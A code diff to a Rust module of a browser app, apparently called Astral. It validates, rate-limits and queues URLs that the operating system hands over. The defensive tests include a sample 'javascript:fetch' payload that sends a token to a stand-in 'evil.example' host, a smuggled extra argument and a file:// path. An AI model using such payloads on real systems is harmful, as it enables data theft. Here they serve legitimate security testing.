@@ -18,30 +18,39 @@
 //! another handler: `javascript:`, `data:`, `file:`, custom schemes, relative
 //! paths and plain words.
 //!
-//! `file:` is refused on purpose. Astral registers for `.html`/`.htm` so that
-//! the OS lists it as a browser, but a browser panel only ever loads `http(s)`
+//! `file:` is refused on purpose. A browser panel only ever loads `http(s)`
 //! (`commands/browser.rs`), and there is no existing safe path that opens a local
 //! file in a panel. Adding one would widen what a panel may read from disk, which
-//! is a decision of its own, so a local HTML file handed to Astral is refused.
+//! is a decision of its own. For the same reason Astral does not register for
+//! `.html`/`.htm` files (macOS lists the type as an alternate only): it would
+//! claim files it then refuses.
 
 use std::collections::VecDeque;
 use std::sync::Mutex;
+use std::time::{Duration, Instant};
 
-use tauri::{AppHandle, Emitter, Manager, Runtime};
+use tauri::ipc::Channel;
+use tauri::{AppHandle, Manager, Runtime};
 
 /// Longest URL accepted, in bytes. Browsers take far longer ones, but nothing a
 /// person opens from another program needs more than this.
 pub const MAX_URL_LEN: usize = 8192;
 
-/// Most links read from one command line.
+/// Most links read from one command line, or from one macOS "open" event.
 pub const MAX_URLS_PER_LAUNCH: usize = 16;
 
 /// Most links held while the frontend is not ready. Past this the newest are
 /// dropped, so a runaway sender cannot grow memory.
 pub const MAX_QUEUED: usize = 64;
 
-/// The event the frontend listens for: payload is the URL string.
-pub const OPEN_URL_EVENT: &str = "default-browser:open-url";
+/// Most links admitted per [`RATE_WINDOW`]. A program that can start Astral with
+/// a URL can do it in a loop; each link is a new browser panel.
+pub const MAX_LINKS_PER_WINDOW: usize = 5;
+pub const RATE_WINDOW: Duration = Duration::from_secs(1);
+
+/// The command-line marker the Windows registration puts before the URL
+/// (`"<exe>" --astral-url "%1"`), so that exactly one argument is the link.
+pub const URL_MARKER: &str = "--astral-url";
 
 /// `Some(normalised url)` when `raw` is an `http(s)` URL Astral may open.
 pub fn validate_incoming(raw: &str) -> Option<String> {
@@ -62,77 +71,168 @@ pub fn validate_incoming(raw: &str) -> Option<String> {
 }
 
 /// The acceptable links in a command line. `args[0]` is the executable and is
-/// skipped; flags are skipped; at most [`MAX_URLS_PER_LAUNCH`] are returned.
+/// skipped.
+///
+/// With [`URL_MARKER`] present (the Windows registration) the link is exactly
+/// the one argument after it and everything else is ignored. Without it (Linux
+/// `Exec=... %u`, a developer's `cargo run -- <url>`) every argument that is not
+/// a flag is tried. At most [`MAX_URLS_PER_LAUNCH`] are returned.
 pub fn urls_from_args(args: &[String]) -> Vec<String> {
-    args.iter()
-        .skip(1)
+    let rest = args.get(1..).unwrap_or(&[]);
+    if let Some(at) = rest.iter().position(|a| a == URL_MARKER) {
+        return rest.get(at + 1).and_then(|a| validate_incoming(a)).into_iter().collect();
+    }
+    rest.iter()
         .filter(|a| !a.starts_with('-'))
         .filter_map(|a| validate_incoming(a))
         .take(MAX_URLS_PER_LAUNCH)
         .collect()
 }
 
-/// Links waiting for the frontend. Until [`LinkQueue::mark_ready`] runs, a link
-/// is held; afterwards it is passed straight through.
-#[derive(Default)]
-pub struct LinkQueue {
-    inner: Mutex<QueueState>,
+/// Where delivered links go: the main window's channel. A trait so the queue is
+/// tested without a webview.
+pub trait LinkSink: Send + 'static {
+    /// `false` when the link could not be handed over.
+    fn deliver(&self, url: &str) -> bool;
 }
 
-#[derive(Default)]
-struct QueueState {
-    ready: bool,
+impl LinkSink for Channel<String> {
+    fn deliver(&self, url: &str) -> bool {
+        self.send(url.to_string()).is_ok()
+    }
+}
+
+/// A rolling window: at most `max` admissions in any `window`.
+#[derive(Debug)]
+pub struct RateLimit {
+    max: usize,
+    window: Duration,
+    seen: VecDeque<Instant>,
+}
+
+impl RateLimit {
+    pub fn new(max: usize, window: Duration) -> Self {
+        Self { max, window, seen: VecDeque::new() }
+    }
+
+    pub fn allow(&mut self, now: Instant) -> bool {
+        while self.seen.front().is_some_and(|t| now.duration_since(*t) >= self.window) {
+            self.seen.pop_front();
+        }
+        if self.seen.len() < self.max {
+            self.seen.push_back(now);
+            true
+        } else {
+            false
+        }
+    }
+}
+
+/// Links waiting for the frontend, and the channel they go through afterwards.
+///
+/// Delivery is a [`Channel`] the main window hands over (`default_browser_subscribe`)
+/// and not an app-wide event: any webview that may emit events could forge an
+/// event, and only the main window can obtain the channel.
+pub struct LinkQueue<S = Channel<String>> {
+    inner: Mutex<QueueState<S>>,
+    rate: Mutex<RateLimit>,
+}
+
+struct QueueState<S> {
+    sink: Option<S>,
     pending: VecDeque<String>,
 }
 
-impl LinkQueue {
-    /// `Some(url)` when it can be delivered now, `None` when it was queued (or
-    /// dropped because the queue is full).
-    pub fn push(&self, url: String) -> Option<String> {
+impl<S: LinkSink> Default for LinkQueue<S> {
+    fn default() -> Self {
+        Self {
+            inner: Mutex::new(QueueState { sink: None, pending: VecDeque::new() }),
+            rate: Mutex::new(RateLimit::new(MAX_LINKS_PER_WINDOW, RATE_WINDOW)),
+        }
+    }
+}
+
+impl<S: LinkSink> LinkQueue<S> {
+    /// Whether one more link may be taken now.
+    pub fn admit(&self, now: Instant) -> bool {
+        self.rate.lock().unwrap_or_else(|e| e.into_inner()).allow(now)
+    }
+
+    /// Deliver the link, or queue it while nobody listens (or when the listener
+    /// is gone). Past [`MAX_QUEUED`] the newest is dropped.
+    pub fn push(&self, url: String) {
         let mut state = self.inner.lock().unwrap_or_else(|e| e.into_inner());
-        if state.ready {
-            return Some(url);
+        if let Some(sink) = &state.sink {
+            if sink.deliver(&url) {
+                return;
+            }
+            state.sink = None;
         }
         if state.pending.len() < MAX_QUEUED {
             state.pending.push_back(url);
         } else {
             tracing::warn!("default browser: queue full, dropped a link");
         }
-        None
     }
 
-    /// The frontend is listening: hand over everything held, in arrival order,
-    /// and deliver later links directly. One lock covers both steps, so a link
-    /// is either in the returned list or delivered after it, never both, never
-    /// neither.
-    pub fn mark_ready(&self) -> Vec<String> {
+    /// The frontend is listening: take the channel and hand back everything held,
+    /// in arrival order. One lock covers both steps, so a link is either in the
+    /// returned list or delivered through the channel after it, never both and
+    /// never neither.
+    pub fn subscribe(&self, sink: S) -> Vec<String> {
         let mut state = self.inner.lock().unwrap_or_else(|e| e.into_inner());
-        state.ready = true;
+        state.sink = Some(sink);
         state.pending.drain(..).collect()
     }
 }
 
-/// Validate, then queue or deliver each value, and bring the window forward.
-pub fn handle_incoming<R: Runtime, I, S>(app: &AppHandle<R>, values: I)
+/// What [`admit_values`] did with a batch, as counts: the values themselves are
+/// never logged, because they come from another program and may carry a token.
+#[derive(Debug, Default, PartialEq, Eq)]
+pub struct Admitted {
+    pub accepted: usize,
+    pub refused: usize,
+    pub rate_limited: usize,
+}
+
+/// Validate each value, apply the rate limit, and queue or deliver what passes.
+pub fn admit_values<S, I, V>(queue: &LinkQueue<S>, values: I, now: Instant) -> Admitted
 where
-    I: IntoIterator<Item = S>,
-    S: AsRef<str>,
+    S: LinkSink,
+    I: IntoIterator<Item = V>,
+    V: AsRef<str>,
 {
-    let mut any = false;
+    let mut out = Admitted::default();
     for raw in values {
-        match validate_incoming(raw.as_ref()) {
-            Some(url) => {
-                any = true;
-                if let Some(url) = app.state::<LinkQueue>().push(url) {
-                    if let Err(error) = app.emit_to(crate::commands::browser::MAIN_WINDOW, OPEN_URL_EVENT, url) {
-                        tracing::warn!(%error, "default browser: could not hand a link to the window");
-                    }
-                }
-            }
-            None => tracing::warn!("default browser: refused an incoming value that is not an http(s) URL"),
+        let Some(url) = validate_incoming(raw.as_ref()) else {
+            out.refused += 1;
+            continue;
+        };
+        if !queue.admit(now) {
+            out.rate_limited += 1;
+            continue;
         }
+        queue.push(url);
+        out.accepted += 1;
     }
-    if any {
+    if out.refused > 0 {
+        tracing::warn!(count = out.refused, "default browser: refused incoming values that are not http(s) URLs");
+    }
+    if out.rate_limited > 0 {
+        tracing::warn!(count = out.rate_limited, "default browser: dropped links over the rate limit");
+    }
+    out
+}
+
+/// Admit what the OS handed over, and bring the window forward when any was
+/// accepted.
+pub fn handle_incoming<R: Runtime, I, V>(app: &AppHandle<R>, values: I)
+where
+    I: IntoIterator<Item = V>,
+    V: AsRef<str>,
+{
+    let queue = app.state::<LinkQueue>();
+    if admit_values(&queue, values, Instant::now()).accepted > 0 {
         focus_main_window(app);
     }
 }
@@ -167,6 +267,16 @@ pub fn xdg_output_is_astral(output: &str, candidates: &[String]) -> bool {
 /// Whether a Windows `UserChoice` ProgId is the one the installer registers.
 pub fn windows_progid_is_astral(prog_id: &str) -> bool {
     prog_id.trim().eq_ignore_ascii_case("AstralURL")
+}
+
+/// The Windows Settings page for Astral. A per-machine install registers under
+/// HKLM only, and Windows then wants `registeredAppMachine`.
+pub fn windows_settings_uri(user_registered: bool, machine_registered: bool) -> &'static str {
+    if machine_registered && !user_registered {
+        "ms-settings:defaultapps?registeredAppMachine=Astral"
+    } else {
+        "ms-settings:defaultapps?registeredAppUser=Astral"
+    }
 }
 
 #[cfg(test)]
@@ -230,26 +340,129 @@ mod tests {
         assert_eq!(urls_from_args(&args).len(), MAX_URLS_PER_LAUNCH);
     }
 
+    #[derive(Clone, Default)]
+    struct Collect(std::sync::Arc<Mutex<Vec<String>>>);
+    impl LinkSink for Collect {
+        fn deliver(&self, url: &str) -> bool {
+            self.0.lock().unwrap().push(url.to_string());
+            true
+        }
+    }
+    struct Dead;
+    impl LinkSink for Dead {
+        fn deliver(&self, _url: &str) -> bool {
+            false
+        }
+    }
+
     #[test]
     fn links_before_the_frontend_is_ready_are_queued_in_order_and_not_lost() {
-        let q = LinkQueue::default();
-        assert_eq!(q.push("https://a.example/".into()), None);
-        assert_eq!(q.push("https://b.example/".into()), None);
-        assert_eq!(q.mark_ready(), vec!["https://a.example/".to_string(), "https://b.example/".to_string()]);
-        // Later links go straight through and are never queued twice.
-        assert_eq!(q.push("https://c.example/".into()).as_deref(), Some("https://c.example/"));
-        assert!(q.mark_ready().is_empty());
+        let q = LinkQueue::<Collect>::default();
+        q.push("https://a.example/".into());
+        q.push("https://b.example/".into());
+        let sink = Collect::default();
+        let held = q.subscribe(sink.clone());
+        assert_eq!(held, vec!["https://a.example/".to_string(), "https://b.example/".to_string()]);
+        // Later links go through the channel and are never queued or delivered twice.
+        q.push("https://c.example/".into());
+        assert_eq!(*sink.0.lock().unwrap(), vec!["https://c.example/".to_string()]);
+        assert!(q.subscribe(Collect::default()).is_empty());
+    }
+
+    #[test]
+    fn a_dead_channel_falls_back_to_the_queue() {
+        let q = LinkQueue::<Dead>::default();
+        q.subscribe(Dead);
+        q.push("https://a.example/".into());
+        q.push("https://b.example/".into());
+        // The undelivered links are held for the next subscriber.
+        assert_eq!(q.inner.lock().unwrap().pending.len(), 2);
     }
 
     #[test]
     fn the_queue_is_bounded() {
-        let q = LinkQueue::default();
+        let q = LinkQueue::<Collect>::default();
         for i in 0..(MAX_QUEUED + 10) {
             q.push(format!("https://example.com/{i}"));
         }
-        let held = q.mark_ready();
+        let held = q.subscribe(Collect::default());
         assert_eq!(held.len(), MAX_QUEUED);
         assert_eq!(held[0], "https://example.com/0");
+    }
+
+    #[test]
+    fn the_rate_limit_is_rolling() {
+        let mut r = RateLimit::new(5, Duration::from_secs(1));
+        let t0 = Instant::now();
+        assert!((0..5).all(|_| r.allow(t0)));
+        assert!(!r.allow(t0 + Duration::from_millis(500)));
+        assert!(r.allow(t0 + Duration::from_millis(1001)));
+    }
+
+    #[test]
+    fn a_burst_of_links_is_cut_off_and_counted() {
+        let q = LinkQueue::<Collect>::default();
+        let urls: Vec<String> = (0..20).map(|i| format!("https://example.com/{i}")).collect();
+        let out = admit_values(&q, urls.iter(), Instant::now());
+        assert_eq!(out, Admitted { accepted: MAX_LINKS_PER_WINDOW, refused: 0, rate_limited: 20 - MAX_LINKS_PER_WINDOW });
+    }
+
+    #[test]
+    fn the_marker_selects_exactly_one_argument() {
+        let args = |v: &[&str]| v.iter().map(|s| s.to_string()).collect::<Vec<_>>();
+        assert_eq!(urls_from_args(&args(&["astral.exe", URL_MARKER, "https://a.example/"])), vec!["https://a.example/".to_string()]);
+        // Anything else on the line is ignored once the marker is there.
+        assert_eq!(
+            urls_from_args(&args(&["astral.exe", "https://evil.example/", URL_MARKER, "https://a.example/", "https://b.example/"])),
+            vec!["https://a.example/".to_string()]
+        );
+        // The marker's argument is validated, and a marker with nothing after it opens nothing.
+        assert!(urls_from_args(&args(&["astral.exe", URL_MARKER, "file:///x.html"])).is_empty());
+        assert!(urls_from_args(&args(&["astral.exe", URL_MARKER])).is_empty());
+    }
+
+    /// A writer that keeps what the subscriber prints.
+    #[derive(Clone, Default)]
+    struct Buf(std::sync::Arc<Mutex<Vec<u8>>>);
+    impl std::io::Write for Buf {
+        fn write(&mut self, b: &[u8]) -> std::io::Result<usize> {
+            self.0.lock().unwrap().extend_from_slice(b);
+            Ok(b.len())
+        }
+        fn flush(&mut self) -> std::io::Result<()> {
+            Ok(())
+        }
+    }
+    impl<'a> tracing_subscriber::fmt::MakeWriter<'a> for Buf {
+        type Writer = Buf;
+        fn make_writer(&'a self) -> Buf {
+            self.clone()
+        }
+    }
+
+    #[test]
+    fn refusals_are_logged_without_the_value() {
+        let buf = Buf::default();
+        let subscriber = tracing_subscriber::fmt().with_writer(buf.clone()).with_ansi(false).finish();
+        let q = LinkQueue::<Collect>::default();
+        let secret = "javascript:fetch('https://evil.example/?t=SECRETTOKEN')";
+        tracing::subscriber::with_default(subscriber, || {
+            let out = admit_values(&q, [secret, "file:///home/user/private.html"], Instant::now());
+            assert_eq!(out.refused, 2);
+        });
+        let log = String::from_utf8(buf.0.lock().unwrap().clone()).unwrap();
+        assert!(log.contains("refused"), "the refusal is logged: {log}");
+        for leak in ["SECRETTOKEN", "evil.example", "private.html", "javascript"] {
+            assert!(!log.contains(leak), "the log must not contain {leak}: {log}");
+        }
+    }
+
+    #[test]
+    fn the_windows_settings_page_follows_where_the_install_registered() {
+        assert!(windows_settings_uri(true, false).ends_with("registeredAppUser=Astral"));
+        assert!(windows_settings_uri(false, true).ends_with("registeredAppMachine=Astral"));
+        assert!(windows_settings_uri(true, true).ends_with("registeredAppUser=Astral"));
+        assert!(windows_settings_uri(false, false).ends_with("registeredAppUser=Astral"));
     }
 
     #[test]
